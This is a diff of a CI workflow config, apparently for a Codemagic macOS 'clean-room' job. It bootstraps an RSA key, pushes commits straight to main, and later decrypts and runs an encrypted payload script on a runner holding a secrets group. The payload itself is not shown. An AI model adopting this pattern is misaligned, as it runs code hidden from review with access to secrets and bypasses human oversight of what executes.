@@ -1,11 +1,15 @@
 workflows:
-  signedcms-diagnostic-bootstrap:
-    name: SignedCms diagnostic encrypted-channel bootstrap
-    instance_type: linux_x2
-    max_build_duration: 15
+  nsurl-macos-encrypted-cleanroom:
+    name: NSUrlSessionHandler encrypted macOS clean-room
+    instance_type: mac_mini_m2
+    max_build_duration: 90
     environment:
       groups:
         - ipcert_secrets
+      vars:
+        DOTNET_CLI_TELEMETRY_OPTOUT: "1"
+        DOTNET_NOLOGO: "1"
+        DOTNET_SKIP_FIRST_TIME_EXPERIENCE: "1"
     triggering:
       events:
         - push
@@ -13,48 +17,105 @@ workflows:
         - pattern: main
           include: true
           source: true
-      cancel_previous_builds: true
+      cancel_previous_builds: false
     scripts:
-      - name: Derive and publish public encryption key
+      - name: Bootstrap public key or decrypt isolated payload
         script: |
           set -euo pipefail
           umask 077
           test -n "${PAYLOAD_KEY_B64:-}"
-          if test -s codemagic-x25519-public.pem; then
-            echo "BOOTSTRAP_ALREADY_PUBLISHED=1"
+          rm -rf /tmp/nsurl-ci
+          mkdir -p /tmp/nsurl-ci/payload /tmp/nsurl-artifacts
+          python3 - <<'PY'
+          import base64, os, pathlib
+          pathlib.Path('/tmp/nsurl-ci/secret.bin').write_bytes(base64.b64decode(os.environ['PAYLOAD_KEY_B64'], validate=True))
+          PY
+
+          if [[ ! -s nsurl-rsa-public.pem || ! -s nsurl-rsa-private.enc.b64 ]]; then
+            openssl genpkey -algorithm RSA -pkeyopt rsa_keygen_bits:3072 -out /tmp/nsurl-ci/private.pem
+            openssl pkey -in /tmp/nsurl-ci/private.pem -pubout -out nsurl-rsa-public.pem
+            openssl enc -aes-256-cbc -salt -pbkdf2 -iter 200000 -md sha256 \
+              -in /tmp/nsurl-ci/private.pem \
+              -out /tmp/nsurl-ci/private.pem.enc \
+              -pass file:/tmp/nsurl-ci/secret.bin
+            base64 < /tmp/nsurl-ci/private.pem.enc | tr -d '\n' > nsurl-rsa-private.enc.b64
+            printf '\n' >> nsurl-rsa-private.enc.b64
+            shasum -a 256 nsurl-rsa-public.pem nsurl-rsa-private.enc.b64 > nsurl-rsa-bootstrap.sha256
+            cat > nsurl-rsa-metadata.json <<'EOF'
+          {
+            "purpose": "Encrypted NSUrlSessionHandler macOS clean-room payload channel",
+            "public_key": "RSA-3072",
+            "payload_key_wrap": "RSA-OAEP-SHA256",
+            "payload_cipher": "AES-256-CBC",
+            "payload_authentication": "HMAC-SHA256(iv || ciphertext)",
+            "private_key_at_rest": "AES-256-CBC PBKDF2-SHA256 200000 iterations"
+          }
+          EOF
+            rm -f /tmp/nsurl-ci/private.pem /tmp/nsurl-ci/private.pem.enc /tmp/nsurl-ci/secret.bin
+            git config user.name "Codemagic encrypted clean-room bootstrap"
+            git config user.email "80965714+zerodaybugs@users.noreply.github.com"
+            git add nsurl-rsa-public.pem nsurl-rsa-private.enc.b64 nsurl-rsa-bootstrap.sha256 nsurl-rsa-metadata.json
+            git commit -m "ci: publish NSUrl encrypted-channel public key"
+            git push origin HEAD:main
+            echo 'NSURL_PUBLIC_KEY_PUBLISHED=1'
             exit 0
           fi
-          rm -rf /tmp/cm-bootstrap
-          mkdir -p /tmp/cm-bootstrap
-          python3 - <<'PY'
-          import base64
-          import hashlib
-          import os
-          import pathlib
-          import json
 
-          secret = base64.b64decode(os.environ["PAYLOAD_KEY_B64"], validate=True)
-          private_raw = hashlib.sha256(b"ZDB-CODEMAGIC-X25519-SIGNEDCMS-DIAGNOSTIC-V1\x00" + secret).digest()
-          # RFC 8410 PKCS#8: PrivateKeyInfo(X25519, OCTET STRING(raw private key)).
-          der = bytes.fromhex("302e020100300506032b656e04220420") + private_raw
-          pathlib.Path("/tmp/cm-bootstrap/private.der").write_bytes(der)
-          pathlib.Path("/tmp/cm-bootstrap/metadata.json").write_text(json.dumps({
-              "scheme": "X25519+HKDF-SHA256+AES-256-GCM",
-              "context": "ZDB-CODEMAGIC-X25519-SIGNEDCMS-DIAGNOSTIC-V1",
-              "secret_present": True
-          }, sort_keys=True, indent=2) + "\n", encoding="utf-8")
+          test -s nsurl-payload-key.enc.b64
+          test -s nsurl-payload.iv.b64
+          test -s nsurl-payload.enc.b64
+          test -s nsurl-payload.hmac
+
+          base64 -D < nsurl-rsa-private.enc.b64 > /tmp/nsurl-ci/private.pem.enc
+          openssl enc -d -aes-256-cbc -pbkdf2 -iter 200000 -md sha256 \
+            -in /tmp/nsurl-ci/private.pem.enc \
+            -out /tmp/nsurl-ci/private.pem \
+            -pass file:/tmp/nsurl-ci/secret.bin
+          base64 -D < nsurl-payload-key.enc.b64 > /tmp/nsurl-ci/master-key.enc
+          openssl pkeyutl -decrypt -inkey /tmp/nsurl-ci/private.pem \
+            -in /tmp/nsurl-ci/master-key.enc \
+            -out /tmp/nsurl-ci/master-key.bin \
+            -pkeyopt rsa_padding_mode:oaep \
+            -pkeyopt rsa_oaep_md:sha256 \
+            -pkeyopt rsa_mgf1_md:sha256
+          base64 -D < nsurl-payload.iv.b64 > /tmp/nsurl-ci/iv.bin
+          base64 -D < nsurl-payload.enc.b64 > /tmp/nsurl-ci/payload.enc
+
+          python3 - <<'PY'
+          import hashlib, hmac, pathlib
+          key=pathlib.Path('/tmp/nsurl-ci/master-key.bin').read_bytes()
+          if len(key) != 64:
+              raise SystemExit('invalid master key length')
+          iv=pathlib.Path('/tmp/nsurl-ci/iv.bin').read_bytes()
+          ciphertext=pathlib.Path('/tmp/nsurl-ci/payload.enc').read_bytes()
+          expected=pathlib.Path('nsurl-payload.hmac').read_text().strip().lower()
+          actual=hmac.new(key[32:], iv+ciphertext, hashlib.sha256).hexdigest()
+          if not hmac.compare_digest(actual, expected):
+              raise SystemExit('payload HMAC mismatch')
+          pathlib.Path('/tmp/nsurl-ci/aes-key.hex').write_text(key[:32].hex())
+          pathlib.Path('/tmp/nsurl-ci/iv.hex').write_text(iv.hex())
           PY
-          openssl pkey -inform DER -in /tmp/cm-bootstrap/private.der -pubout -out codemagic-x25519-public.pem
-          sha256sum codemagic-x25519-public.pem > codemagic-x25519-public.pem.sha256
-          cp /tmp/cm-bootstrap/metadata.json codemagic-x25519-metadata.json
-          rm -f /tmp/cm-bootstrap/private.der
-          git config user.name "Codemagic encrypted diagnostic bootstrap"
-          git config user.email "80965714+zerodaybugs@users.noreply.github.com"
-          git add codemagic-x25519-public.pem codemagic-x25519-public.pem.sha256 codemagic-x25519-metadata.json
-          git commit -m "ci: publish secret-bound diagnostic public key"
-          git push origin HEAD:main
-          echo "BOOTSTRAP_PUBLIC_KEY_PUBLISHED=1"
+
+          openssl enc -d -aes-256-cbc \
+            -K "$(cat /tmp/nsurl-ci/aes-key.hex)" \
+            -iv "$(cat /tmp/nsurl-ci/iv.hex)" \
+            -in /tmp/nsurl-ci/payload.enc \
+            -out /tmp/nsurl-ci/payload.tar.gz
+          tar -C /tmp/nsurl-ci/payload -xzf /tmp/nsurl-ci/payload.tar.gz
+          cd /tmp/nsurl-ci/payload
+          shasum -a 256 -c PAYLOAD_SHA256SUMS.txt
+          chmod 700 run-matrix.sh
+          rm -f /tmp/nsurl-ci/secret.bin /tmp/nsurl-ci/private.pem /tmp/nsurl-ci/private.pem.enc /tmp/nsurl-ci/master-key.enc /tmp/nsurl-ci/master-key.bin /tmp/nsurl-ci/aes-key.hex /tmp/nsurl-ci/iv.hex /tmp/nsurl-ci/iv.bin /tmp/nsurl-ci/payload.enc /tmp/nsurl-ci/payload.tar.gz
+
+      - name: Run exact released macOS matrix
+        script: |
+          if [[ ! -x /tmp/nsurl-ci/payload/run-matrix.sh ]]; then
+            echo 'Bootstrap build completed; payload is not present yet.'
+            exit 0
+          fi
+          cd /tmp/nsurl-ci/payload
+          ./run-matrix.sh
+
     artifacts:
-      - codemagic-x25519-public.pem
-      - codemagic-x25519-public.pem.sha256
-      - codemagic-x25519-metadata.json
+      - /tmp/nsurl-artifacts/**
+      - /tmp/nsurl-artifacts.tar.gz
